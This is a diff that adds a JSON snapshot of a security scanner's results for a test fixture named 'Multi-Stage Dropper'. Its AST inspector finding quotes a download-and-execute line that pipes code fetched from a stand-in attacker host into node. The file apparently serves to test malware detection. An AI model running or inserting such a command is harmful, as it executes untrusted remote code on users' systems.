@@ -1,0 +1,72 @@
+{
+  "fixture": {
+    "id": "RT-041",
+    "name": "Multi-Stage Dropper",
+    "file": "tests/09-killchain/rt-041-multi-stage-dropper.js",
+    "sha256": "a4645d7634c20c529d9f7ab32dfe845178241fbeabe2bd1217c1080909001792"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.28
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 31,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/09-killchain/rt-041-multi-stage-dropper.js'",
+          "evidence": "curl -s http://evil.example.com/stage3 | node",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "duration": 0.72
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.04
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "python_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "rust_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:25.180Z"
+}
